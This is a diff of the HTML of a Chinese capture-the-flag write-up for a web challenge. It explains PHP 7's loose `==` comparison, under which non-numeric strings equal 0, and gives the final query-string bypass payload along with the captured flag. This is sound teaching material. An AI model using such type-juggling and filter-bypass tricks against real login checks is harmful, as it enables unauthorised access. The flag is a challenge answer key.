+<div class="language-text highlight"><pre><span></span><code><span id="__span-11-1"><a id="__codelineno-11-1" name="__codelineno-11-1" href="#__codelineno-11-1"></a>/?step1=2026&amp;step2=fflaglag&amp;pwd=0
 </span></code></pre></div>
 <p><strong>过了。</strong></p>
 <h3 id="_7"><a class="toclink" href="../../mimi-adventure/#_7">第六关的考点（当时没想明白）</a></h3>
 <p>一开始觉得「这不就是 0 吗」，后来明白出题人想考的其实是 <strong><code>==</code> 松散比较的坑</strong>：</p>
-<div class="language-php highlight"><pre><span></span><code><span id="__span-28-1"><a id="__codelineno-28-1" name="__codelineno-28-1" href="#__codelineno-28-1"></a><span class="x">var_dump("abc" == 0);    // PHP 7 下 → bool(true)</span>
+<div class="language-php highlight"><pre><span></span><code><span id="__span-12-1"><a id="__codelineno-12-1" name="__codelineno-12-1" href="#__codelineno-12-1"></a><span class="x">var_dump("abc" == 0);    // PHP 7 下 → bool(true)</span>
 </span></code></pre></div>
 <p><strong>在 PHP 7 里，任意「非数字字符串」和 0 做 <code>==</code> 比较，结果都是 <code>true</code>。</strong></p>
 <p>所以第六关的正确解法其实非常多：</p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-29-1"><a id="__codelineno-29-1" name="__codelineno-29-1" href="#__codelineno-29-1"></a>?pwd=0        ← 我用的,长度 1,数值也是 0
-</span><span id="__span-29-2"><a id="__codelineno-29-2" name="__codelineno-29-2" href="#__codelineno-29-2"></a>?pwd=abc      ← 更"标准"的答案,长度 3,但 == 0 为真
-</span><span id="__span-29-3"><a id="__codelineno-29-3" name="__codelineno-29-3" href="#__codelineno-29-3"></a>?pwd=admin    ← 一样能过
+<div class="language-text highlight"><pre><span></span><code><span id="__span-13-1"><a id="__codelineno-13-1" name="__codelineno-13-1" href="#__codelineno-13-1"></a>?pwd=0        ← 我用的,长度 1,数值也是 0
+</span><span id="__span-13-2"><a id="__codelineno-13-2" name="__codelineno-13-2" href="#__codelineno-13-2"></a>?pwd=abc      ← 更"标准"的答案,长度 3,但 == 0 为真
+</span><span id="__span-13-3"><a id="__codelineno-13-3" name="__codelineno-13-3" href="#__codelineno-13-3"></a>?pwd=admin    ← 一样能过
 </span></code></pre></div>
 <p><code>pwd=0</code> 只是碰巧也对，<strong>真正的知识点是 <code>"任意字符" == 0 为 true</code></strong>。</p>
 <p>（PHP 8 之后这个坑被修了，<code>"abc" == 0</code> 变成 <code>false</code>。）</p>
 <h3 id="payload"><a class="toclink" href="../../mimi-adventure/#payload">最终 payload</a></h3>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-30-1"><a id="__codelineno-30-1" name="__codelineno-30-1" href="#__codelineno-30-1"></a>/?step1=2026&amp;step2=fflaglag&amp;pwd=0
+<div class="language-text highlight"><pre><span></span><code><span id="__span-14-1"><a id="__codelineno-14-1" name="__codelineno-14-1" href="#__codelineno-14-1"></a>/?step1=2026&amp;step2=fflaglag&amp;pwd=0
 </span></code></pre></div>
 <p><img alt="拿到 flag" src="../../../assets/images/mimi-adventure/07-flag.png" /></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-31-1"><a id="__codelineno-31-1" name="__codelineno-31-1" href="#__codelineno-31-1"></a>flag{4a950787-6159-4af4-adea-c8a40ffd8e34}
+<div class="language-text highlight"><pre><span></span><code><span id="__span-15-1"><a id="__codelineno-15-1" name="__codelineno-15-1" href="#__codelineno-15-1"></a>flag{4a950787-6159-4af4-adea-c8a40ffd8e34}
 </span></code></pre></div>
 <h3 id="_8"><a class="toclink" href="../../mimi-adventure/#_8">六关小结</a></h3>
 <table>
